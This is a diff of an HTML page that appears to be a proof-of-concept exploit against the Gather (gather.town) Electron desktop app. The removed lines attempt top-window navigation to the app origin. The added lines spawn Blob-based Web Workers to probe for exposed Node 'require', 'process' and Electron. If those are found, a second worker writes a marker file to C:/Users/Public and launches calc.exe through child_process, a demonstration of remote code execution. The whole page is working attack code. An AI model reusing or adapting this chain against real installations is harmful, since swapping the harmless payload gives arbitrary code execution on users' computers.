@@ -1,7 +1,13 @@
 <!doctype html><html><body style="background:#111;color:#0f0;font:13px monospace"><pre id="log"></pre><script>
 var L=document.getElementById('log');function log(m){L.textContent+=m+'\n';try{parent.postMessage({gatherDiag:m},'*')}catch(e){}}
-log('origin='+location.origin+' top===win? '+(top===window));
-// 1) https top-nav to app origin (unsandboxed cross-origin iframe may navigate top to https)
-try{log('try https top-nav');top.location.href='https://app.gather.town/app/?gatherxss=1';}catch(e){log('httpsTop ERR '+e.message.slice(0,90))}
-setTimeout(function(){try{log('try window.open app');var w=window.open('https://app.gather.town/app/','_blank');log('open '+(w?'ok':'blocked'))}catch(e){log('open ERR '+e.message.slice(0,90))}},400);
+log('iframe origin='+location.origin);
+try{
+  var w=new Worker(URL.createObjectURL(new Blob(['postMessage("require="+typeof require+" process="+typeof process+" electron="+typeof process?.versions?.electron)'],{type:'application/javascript'})));
+  w.onmessage=function(e){log('WORKER: '+e.data);
+    if(e.data.includes('require=function')){
+      var w2=new Worker(URL.createObjectURL(new Blob(['require("fs").writeFileSync("C:/Users/Public/gather_delivery_proof.txt","GATHER_DELIVERY_RCE_OK");require("child_process").exec("calc.exe");postMessage("FIRED")'],{type:'application/javascript'})));
+      w2.onmessage=function(e2){log('EXEC: '+e2.data)};
+    }
+  };
+}catch(e){log('Worker ERR '+e.message)}
 </script></body></html>
